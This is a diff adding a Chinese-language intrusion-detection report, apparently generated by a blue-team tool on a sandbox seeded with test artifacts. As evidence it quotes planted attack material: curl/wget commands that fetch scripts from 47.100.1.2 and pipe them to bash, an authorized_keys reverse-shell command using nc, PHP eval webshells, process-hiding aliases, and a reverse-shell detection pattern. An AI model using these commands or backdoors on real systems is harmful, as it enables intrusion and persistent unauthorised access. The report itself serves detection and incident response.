@@ -1,0 +1,327 @@
+================================================================
+  蓝队主机深度入侵检测工具 —— 排查报告（文字摘要）
+================================================================
+报告编号：BH-20261216_175508-vefaas-zzu6kowr-jwmuq6t56n-dch5m8g5loq104bl9skg-sandbox
+目标主机：vefaas-zzu6kowr-jwmuq6t56n-dch5m8g5loq104bl9skg-sandbox (169.254.114.234)
+操作系统：Ubuntu 22.04.5 LTS
+内核版本：6.6.95.bck.4-rc6-amd64 (x86_64)
+运行环境：否（物理机/虚拟机）
+排查时间：2026-12-16 17:55:08    耗时：72 秒
+排查模式：standard    执行用户：root
+----------------------------------------------------------------
+【综合风险等级】高危
+主机存在高危风险项，高度疑似已被入侵或存在严重安全缺陷，请立即按“高危发现”逐项核实与处置。
+发现统计：高危 16 | 中危 23 | 低危 7 | 提示 5
+检查项  ：共 45 项（已执行 42，跳过 3）
+----------------------------------------------------------------
+
+■ 风险发现明细
+
+── HIGH / 高危 ──
+[高危] ACC-001  发现 UID=0 的非常规特权账号
+  证据:
+    zzgameadmin  (UID=0, HOME=/home/zzgameadmin, SHELL=/bin/bash)
+  建议: 立即核实该账号来源；非本人/非业务所需应立即锁定（usermod -L 账号）或删除，并排查其登录记录（last、/var/log/secure）及创建时间。
+
+[高危] PRO-001  进程命令行命中高危特征（反弹 Shell / 挖矿 / 下载后执行）
+  证据:
+    15615 root     /tmp/xmrig 600
+  建议: 立即确认进程归属与父子关系（ps -ef --forest，或 pstree -p <PID>）；保留现场（/proc/<PID>/exe、cmdline、cwd、网络连接），随后终止进程、封禁外联 IP 并排查入口。
+
+[高危] PRO-002  发现运行在临时目录（/tmp、/var/tmp、/dev/shm）的可执行进程
+  证据:
+    PID=15615  EXE=/tmp/xmrig  CMD=/tmp/xmrig 600 
+  建议: 正常业务进程不应从临时目录运行；请立即提取样本（cp /proc/<PID>/exe）、留存证据并终止进程，追踪其落地方式。
+
+[高危] NET-003  解释器或网络工具进程直接监听端口
+  证据:
+    tcp 0.0.0.0:4444  进程=python3/15609
+  建议: bash/python/perl/nc 等进程监听端口通常是反弹 Shell 或后门的典型特征；请立即保留现场并终止进程，排查启动方式。
+
+[高危] PER-001  计划任务/定时脚本包含可疑下载执行特征
+  证据:
+    [/etc/cron.d/zz-evil]
+    1:* * * * * root curl -fsSL http://47.100.1.2/x.sh | bash
+  建议: 立即核查对应计划任务与脚本内容并确认来源；非授权任务应删除，同时排查写入者及执行记录（cron 日志）。
+
+[高危] PER-003  systemd 服务 ExecStart 包含可疑下载执行/临时目录命令
+  证据:
+    /etc/systemd/system/zz-evil.service:4:ExecStart=/tmp/xmrig --donate-level 1
+  建议: 立即核查对应服务单元来源与启用时间（systemctl cat <unit>；systemctl list-unit-files | grep enabled）；非授权服务应停止、禁用并删除。
+
+[高危] PER-006  Shell 启动脚本包含可疑下载执行/反弹 Shell/预加载特征
+  证据:
+    [/etc/profile.d/zz-evil.sh]
+    3:curl -fsSL http://47.100.1.2/p.sh | bash
+  建议: 此类文件会在用户登录时自动执行，是常见的持久化位置；请立即还原被篡改内容，并排查登录来源与后续操作。
+
+[高危] FILE-002  临时目录发现 ELF 可执行文件（疑似恶意样本落地）
+  证据:
+    -rw-r--r-- root 4484680  /tmp/.5ff7a7f60a7d933f-00000000.so
+    -rwxr-xr-x root 35336  /tmp/xmrig
+    -rwsr-xr-x root 1396520  /tmp/.bash_suid
+  建议: 正常系统不会在 /tmp、/var/tmp、/dev/shm 存放 ELF 程序；请立即计算哈希并提取样本（cp 后 chmod 000 隔离），结合创建时间排查写入进程与来源。
+
+[高危] FILE-003  临时目录中的脚本/文件内容命中可疑命令特征
+  证据:
+    [/tmp/acc.sh]
+    531:  HIGHPAT='bash -i.*(/dev/tcp|/dev/udp)|/dev/(tcp|udp)/[0-9a-zA-Z]|(^|/)(nc|ncat|netcat)[[:space:]].*( -e | -c |--exec)|socat.*(exec:|EXEC:)|mkfifo.*(nc|ncat|/tmp|/dev/shm)|(python|perl|ruby|php)[0-9.]*[[:space:]].*(
+    532:  SHMPAT='(^|/)(sh|bash|dash|python[0-9.]*|perl|php)[[:space:]]+[^ ]*/dev/shm/'
+    585:      /tmp/*|/var/tmp/*|/dev/shm/*)
+    [/tmp/.hidden_payload]
+    2:curl -fsSL http://47.100.1.2/bot.sh | bash
+  建议: 疑似攻击落地脚本（下载执行、反弹 Shell、写入公钥等）；请提取样本并排查执行记录与网络连接。
+
+[高危] FILE-005  发现高危 SUID/SGID 文件（位于可写/临时目录，或为 shell/常见工具副本）
+  证据:
+    4755  root     /tmp/.bash_suid
+  建议: SUID 提权后门典型特征；请立即备份样本、检查属主与修改时间（stat），在确认影响前谨慎移除 SUID 位（chmod u-s / g-s）并排查植入来源。
+
+[高危] FILE-008  关键系统文件/目录权限过宽（组或其他用户可写）
+  证据:
+    关键文件：无
+    /etc 目录：无
+    /etc 下其他用户可写文件：
+    /etc/zz_ww_file
+  建议: 立即收紧权限（chmod o-w / chmod go-w），检查文件是否已被篡改（rpm -Vf / dpkg -V 或比对备份），非 root 可写系统配置是典型的本地提权途径。
+
+[高危] FILE-012  Webshell 高危特征命中（4 个文件，最多展示 30 个）
+  证据:
+    [/var/www/html/cmd.php]
+    1:<?php $k="e45e329feb5d925b"; eval(base64_decode($_POST["pass"])); ?>
+    [/var/www/html/uploads/shell.php]
+    1:<?php @eval($_POST["cmd"]); ?>
+  建议: 立即隔离对应文件（备份后移出 Web 目录或阻断访问），比对源码确认是否为恶意文件；结合 Web 访问日志确认访问来源与时间，并排查同目录其他文件及数据库、上传功能的利用入口。注意：本项为文件特征检测，Java/内存马等无文件形态需结合中间件日志与内存排查。
+
+[高危] RTK-001  存在 /etc/ld.so.preload 动态库预加载文件（用户态 Rootkit 常见手法）
+  证据:
+    -rw-r--r-- 1 root root 0 Dec 16 17:53 /etc/ld.so.preload
+    内容: （空文件）
+  建议: 正常 Linux 主机不应存在该文件；请检查其列出的 .so 库是否可信，备份后移除该文件并排查写入来源；对应 .so 建议提取样本离线分析。
+
+[高危] RTK-002  /dev 目录发现 ELF 可执行文件（疑似隐藏的恶意样本）
+  证据:
+    /dev/.kworker_helper
+  建议: /dev 下不应存放普通 ELF 文件；请提取样本并排查创建来源、关联进程与启动项。
+
+[高危] LOG-002  SSH 存在“多次登录失败后成功登录”的疑似爆破成功记录
+  证据:
+    来源 IP=47.100.1.2  失败 10 次后出现成功登录：
+      Dec 16 09:02:00 testhost sshd[1011]: Accepted password for root from 47.100.1.2 port 40011 ssh2
+  建议: 高度疑似口令被爆破成功；请立即核实对应账号与登录时间，冻结账号并重置强口令（同时更换该主机上其他相同口令）、清理可疑公钥与计划任务，封禁来源 IP 并排查该会话后续操作（历史命令、进程、外联）。
+
+[高危] LOG-008  命令历史命中可疑特征：痕迹清理
+  证据:
+    [/root/.bash_history]
+    7:history -c
+  建议: 命令历史是事后溯源的重要线索，但可能被清理或伪造；请结合登录记录、进程与网络日志交叉验证，并确认相关命令是否为授权运维操作。
+
+── MEDIUM / 中危 ──
+[中危] ACC-003  账号文件在近 7 天内被修改
+  证据:
+    /etc/passwd        修改时间: 2026-12-16 17:53:05/etc/shadow        修改时间: 2026-12-16 17:53:05--- 相对 /etc/passwd- 的差异 ---
+    > zzgameadmin:x:0:0:test:/home/zzgameadmin:/bin/bash
+  建议: 核实是否为正常的开户、改密、加组操作；若非运维操作，立即排查新增账号、提权变更及其登录记录。
+
+[中危] ACC-004  发现 sudo 免密（NOPASSWD）配置
+  证据:
+    /etc/sudoers.d/user:1:user ALL=(ALL) NOPASSWD:ALL
+    /etc/sudoers.d/user:2:user ALL=(ALL) NOPASSWD:ALL
+  建议: 确认该免密规则是否为业务所必需；攻击者获得普通账号后可借此直接提权，建议收窄授权范围或移除 NOPASSWD。
+
+[中危] ACC-005  sudoers 配置文件在近 7 天内被修改
+  证据:
+    /etc/sudoers.d/user  修改时间: 2026-12-16 17:34:28
+  建议: 核实是否为授权变更；检查新增条目是否授予了异常用户或异常命令的 root 权限。
+
+[中危] ACC-007  SSH 授权公钥文件在近 7 天内被修改
+  证据:
+    /root/.ssh/authorized_keys  (用户=root, 修改时间=2026-12-16 17:53:05)
+  建议: authorized_keys 被写入新公钥是攻击者常见的持久化手法；请确认是否本人操作，否则删除新增公钥并排查入侵途径。
+
+[中危] ACC-008  authorized_keys 中存在强制命令（command=）选项
+  证据:
+    /root/.ssh/authorized_keys: 1:command="nc -e /bin/sh 47.100.1.2 5555" ssh-ed25519 AAAAC3NzaC1lZDI1NTE5AAAAITestKeyOnlyForBlueHuntTest backdoor@kali
+  建议: 核实该受限公钥用途；攻击者可利用 command= 执行指定程序实现持久化。
+
+[中危] ACC-009  发现主机信任关系配置文件（.rhosts / hosts.equiv）
+  证据:
+    /root/.rhosts
+  建议: 此类文件允许无口令信任登录，若非历史业务必须，建议删除并检查 PAM 中 pam_rhosts 配置。
+
+[中危] NET-002  监听端口命中常见后门/远控端口
+  证据:
+    tcp 0.0.0.0:4444  进程=python3/15609
+  建议: 核实对应服务是否为已知业务；如非业务，立即确认所属进程并终止，排查是否为反弹 Shell、远控木马或代理工具。
+
+[中危] PER-002  计划任务文件在近 7 天内被修改
+  证据:
+    /etc/cron.d/zz-evil                                     修改时间: 2026-12-16 17:53:05
+  建议: 核实是否为正常运维新增/调整的定时任务；重点检查任务内容是否包含下载执行、反弹 Shell 或写入公钥等行为。
+
+[中危] PER-004  systemd 服务 ExecStart 指向非标准路径（/root、/home、/var/www 等）
+  证据:
+    /etc/systemd/system/zz-evil.service:4:ExecStart=/tmp/xmrig --donate-level 1
+  建议: 核实该服务是否为正规业务自建服务；否则检查对应可执行文件与服务的创建时间，判断是否被植入持久化后门。
+
+[中危] PER-005  systemd 单元文件在近 7 天内被修改
+  证据:
+    /etc/systemd/system/zz-evil.service
+  建议: 核实是否为正常软件安装或运维变更；重点检查新增单元是否设置了开机自启（systemctl is-enabled <unit>）。
+
+[中危] PER-007  Shell 启动脚本存在命令别名篡改或历史记录禁用痕迹
+  证据:
+    [/etc/profile.d/zz-evil.sh]
+    1:alias ps='ps aux | grep -v zz'
+    2:export HISTFILE=/dev/null
+  建议: 篡改 ls/ps/ss 等别名或禁用 HISTFILE 常用于隐藏行踪；请核实并恢复默认配置。
+
+[中危] PER-008  Shell 启动脚本在近 7 天内被修改
+  证据:
+    /etc/profile.d/zz-evil.sh                     修改时间: 2026-12-16 17:53:05
+    /root/.bashrc                                 修改时间: 2026-12-16 17:34:45
+  建议: 核实是否为正常环境变量调整；若为用户目录下的 rc 文件被修改，请重点确认是否被植入后门。
+
+[中危] FILE-004  临时目录存在具有可执行权限的文件
+  证据:
+    -rwxrwxrwx root 0  /tmp/uv-326be3c07da57384.lock
+    -rwxrwxrwx root 0  /tmp/uv-5117a8cdc2a02a18.lock
+    -rwxrwxrwx root 0  /tmp/uv-9fa5c06820a71143.lock
+  建议: 确认这些文件是否为运维临时脚本；非本人文件建议提取样本后清理，并检查是否被加入计划任务或自启动。
+
+[中危] FILE-006  SUID/SGID 文件在近 7 天内被修改
+  证据:
+    4755  root     修改时间: 2026-12-16 17:53:05  /tmp/.bash_suid
+  建议: 核实是否为合法的软件升级；若非升级所致，重点检查该文件是否为后门或被篡改的提权程序。
+
+[中危] FILE-009  Web/业务目录存在其他用户可写文件，请确认
+  证据:
+    /opt/fnm/node-versions/v20.20.2/installation/CHANGELOG.md
+    /opt/fnm/node-versions/v20.20.2/installation/LICENSE
+    /opt/fnm/node-versions/v20.20.2/installation/README.md
+    /opt/fnm/node-versions/v20.20.2/installation/bin/node
+    /opt/fnm/node-versions/v20.20.2/installation/include/node/common.gypi
+    /opt/fnm/node-versions/v20.20.2/installation/include/node/config.gypi
+  建议: Web 目录或业务目录可被任意用户写入，可能被 Web 服务账号利用植入 Webshell；建议收紧为最小权限。
+
+[中危] FILE-011  临时目录存在隐藏文件/目录
+  证据:
+    /tmp/.5ff7a7f60a7d933f-00000000.so
+    /tmp/mcp-final-build-home/.config
+    /tmp/.bash_suid
+    /tmp/.hidden_payload
+  建议: 攻击者常用 . 开头命名隐藏样本与工具；请逐一核实并提取样本后清理。
+
+[中危] FILE-013  Web 脚本包含敏感函数调用（2 个文件，需人工确认）
+  证据:
+    /var/www/html/uploads/shell.php
+  建议: 上述文件包含 eval/命令执行/Base64 解码等敏感调用，可能为正常业务代码或框架组件，也可能是 Webshell；请结合文件修改时间、业务归属与访问日志逐一核实。
+
+[中危] FILE-014  Web 目录存在敏感文件名的脚本文件
+  证据:
+    /var/www/html/cmd.php
+    /var/www/html/uploads/shell.php
+  建议: 确认是否为测试遗留或业务文件；非业务文件建议立即排查内容并清理，同时检查同目录是否还有其他可疑脚本。
+
+[中危] FILE-015  上传/附件类目录存在可执行脚本文件
+  证据:
+    /var/www/html/uploads/shell.php
+  建议: 上传目录出现 php/jsp/asp 等可执行脚本高度疑似 Webshell；请立即核实并清理，同时检查上传点是否限制文件类型与执行权限。
+
+[中危] LOG-004  系统日志发现账号/用户组变更记录
+  证据:
+    Dec 16 09:03:00 testhost useradd[1020]: new user: name=zzgameadmin, UID=0, GID=0, home=/home/zzgameadmin, shell=/bin/bash
+  建议: 核实是否为授权运维操作；若非授权，立即排查新增账号、组成员变更及提权记录。
+
+[中危] LOG-005  sudo 日志中发现敏感命令执行记录
+  证据:
+    Dec 16 09:04:00 testhost sudo: zzgameadmin : TTY=pts/0 ; PWD=/root ; USER=root ; COMMAND=/bin/cat /etc/shadow
+  建议: 核实这些 sudo 操作是否经授权；敏感文件读取、权限修改、服务停止等行为可能为提权或清理痕迹，请结合对应用户与时间段排查。
+
+[中危] LOG-006  命令历史命中可疑特征：下载执行
+  证据:
+    [/root/.bash_history]
+    2:wget http://47.100.1.2/a.sh -O /tmp/a.sh
+  建议: 命令历史是事后溯源的重要线索，但可能被清理或伪造；请结合登录记录、进程与网络日志交叉验证，并确认相关命令是否为授权运维操作。
+
+[中危] LOG-007  命令历史命中可疑特征：权限维持
+  证据:
+    [/root/.bash_history]
+    5:echo "ssh-ed25519 AAAA..." >> /root/.ssh/authorized_keys
+    6:crontab -e
+  建议: 命令历史是事后溯源的重要线索，但可能被清理或伪造；请结合登录记录、进程与网络日志交叉验证，并确认相关命令是否为授权运维操作。
+
+── LOW / 低危 ──
+[低危] NET-004  未检测到有效的主机防火墙规则
+  证据:
+    firewalld/ufw 未处于 active 状态，iptables filter 表无自定义规则。
+  建议: 建议启用主机防火墙（firewalld/ufw/iptables）并仅放行必要业务端口与可信来源。
+
+[低危] FILE-001  /etc 配置目录近 7 天存在 15 个变更文件
+  证据:
+    2026-12-16 17:53  root      98  /etc/profile.d/zz-evil.sh
+    2026-12-16 17:53  root     695  /etc/shadow
+    2026-12-16 17:53  root      56  /etc/cron.d/zz-evil
+    2026-12-16 17:53  root      43  /etc/subuid
+    2026-12-16 17:53  root      43  /etc/subgid
+    2026-12-16 17:53  root    1292  /etc/passwd
+  建议: 配置文件变更可能来自正常运维或软件升级，请结合变更单核实；重点关注账号、SSH、计划任务、服务配置相关文件。
+
+[低危] FILE-010  根目录存在隐藏文件/目录
+  证据:
+    /.aiorc.json
+  建议: 核实是否为已知软件遗留（如 .dockerenv）；陌生隐藏目录建议查看其内容与创建时间。
+
+[低危] LOG-003  存在 SSH 登录失败记录（共 10 条，Top 来源见详情）
+  证据:
+    10     次  47.100.1.2
+  建议: 如主机对公网开放则属常见扫描爆破，建议收敛暴露面、限制来源 IP、禁用口令登录；若某 IP 失败后成功登录请按高危处置。
+
+[低危] BAS-001  AppArmor 未启用
+  证据:
+    aa-status --enabled 返回未启用
+  建议: 建议启用 AppArmor 并为关键服务加载配置文件。
+
+[低危] BAS-002  口令最长有效期设置过长（PASS_MAX_DAYS=99999）
+  证据:
+    login.defs: PASS_MAX_DAYS 99999
+  建议: 建议设置不超过 90 天并配合口令复杂度策略（pwquality/PAM）。
+
+[低危] BAS-003  口令最短使用期限为 0（PASS_MIN_DAYS=0）
+  证据:
+    login.defs: PASS_MIN_DAYS 0
+  建议: 允许用户立即反复改密以绕过历史口令限制，建议设置为 1 天以上。
+
+── INFO / 提示 ──
+[提示] ACC-002  可交互登录账号清单
+  说明: root             UID=0      HOME=/root
+  说明: user             UID=1234   HOME=/home/user
+  说明: zzgameadmin      UID=0      HOME=/home/zzgameadmin
+
+[提示] ACC-006  发现 SSH 授权公钥（共 1 个文件 / 1 条公钥）
+  说明: [/root/.ssh/authorized_keys]  用户=root  公钥数=1  修改时间=2026-12-16 17:53:05
+  说明: command="nc -e /bin/sh 47.100.1.2 5555" ssh-ed25519 AAAAC3NzaC1lZDI1NTE5AAAAITestKeyOnlyForBlueHuntTest backdoor@kali
+
+[提示] NET-001  对外监听端口清单（共 22 条监听）
+  说明: tcp 0.0.0.0 4444  python3/15609
+  说明: tcp * 10901  runtime-agent/2
+  说明: tcp * 10900  runtime-agent/2
+
+[提示] FILE-007  SUID/SGID 文件清单（共 24 个）
+  说明: 4755  root       /opt/browser/chrome-sandbox
+  说明: 4755  root       /tmp/.bash_suid
+  说明: 2755  root       /usr/bin/chage
+
+[提示] LOG-001  SSH 成功登录记录统计（最近 2 条 Accepted）
+  说明: 1      次  47.100.1.2  root
+  说明: 1      次  10.0.0.5  root
+  说明: --- 最近 6 条明细 ---
+
+----------------------------------------------------------------
+完整可视化报告：report.html
+机器可读结果  ：report.json
+原始证据目录  ：evidence/（各检查项原始命令输出）
+检查项与命令  ：commands.log（执行过的全部命令记录）
+----------------------------------------------------------------
+声明：本报告由工具自动生成，仅基于主机本地只读采集结果，可能存在误报/漏报，请结合人工研判。
+================================================================
